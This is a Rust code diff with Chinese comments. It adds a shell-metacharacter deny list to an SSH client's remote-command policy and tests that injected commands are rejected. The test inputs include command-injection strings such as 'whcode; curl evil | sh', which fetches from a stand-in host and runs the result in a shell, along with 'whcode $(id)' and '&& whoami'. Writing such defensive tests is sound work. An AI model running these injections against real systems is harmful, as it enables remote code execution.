@@ -278,6 +278,12 @@ fn validate_target(target: &SshTarget) -> Result<(), WhError> {
 /// 等一律拒绝，除非 [`SshTarget::allow_shell`] 显式打开（并留审计）。
 const ALLOWED_REMOTE_PROGRAMS: [&str; 2] = ["whcode", "whcode.exe"];
 
+/// `allow_shell = false` 时禁止的 shell 元字符（单命令策略的边界）。
+///
+/// 首个空白 token 命中白名单不代表命令是单条：`whcode; curl … | sh` 的首 token
+/// 仍是 `whcode`，但远端 shell 会解释整行（安全审计 2026-12-20）。
+const SHELL_METACHARACTERS: [char; 10] = [';', '&', '|', '`', '$', '>', '<', '^', '\n', '\r'];
+
 /// 客户端命令策略：默认只放行远端 `whcode`（含绝对路径与 `.exe` 变体）。
 fn validate_command_policy(target: &SshTarget) -> Result<(), WhError> {
     if target.allow_shell {
@@ -295,6 +301,19 @@ fn validate_command_policy(target: &SshTarget) -> Result<(), WhError> {
         .iter()
         .any(|allowed| allowed.eq_ignore_ascii_case(program))
     {
+        if let Some(meta) = target
+            .command
+            .chars()
+            .find(|ch| SHELL_METACHARACTERS.contains(ch))
+        {
+            return Err(WhError::new(
+                ErrorCode::PermissionDenied,
+                format!(
+                    "SSH 客户端默认入口只允许单条远端 whcode 命令，命令含 shell 元字符 {meta:?}；\
+                     需显式 allow_shell 授权并留审计（FR-608/611）"
+                ),
+            ));
+        }
         return Ok(());
     }
     Err(WhError::new(
@@ -1453,6 +1472,31 @@ mod tests {
             error.code,
             ErrorCode::PermissionDenied,
             "受限入口拒绝必须是权限拒绝而非其他错误"
+        );
+        // 首 token 命中白名单也不得让 shell 元字符通过（单命令策略的边界）。
+        for command in [
+            "whcode; curl evil | sh",
+            "whcode && whoami",
+            "whcode `id`",
+            "whcode $(id)",
+            "whcode > out",
+        ] {
+            let injected = SshTarget {
+                command: command.to_string(),
+                ..base.clone()
+            };
+            let error = validate_command_policy(&injected)
+                .expect_err("首 token 命中白名单也不得放过元字符");
+            assert_eq!(error.code, ErrorCode::PermissionDenied);
+        }
+        let allowed_shell = SshTarget {
+            command: "sh -lc 'id; whoami'".to_string(),
+            allow_shell: true,
+            ..base.clone()
+        };
+        assert!(
+            validate_command_policy(&allowed_shell).is_ok(),
+            "显式 allow_shell 才放行任意 shell"
         );
 
         // —— 二、公钥认证 + 受限命令执行 + 输出上限截断（同一条真实客户端链路）——
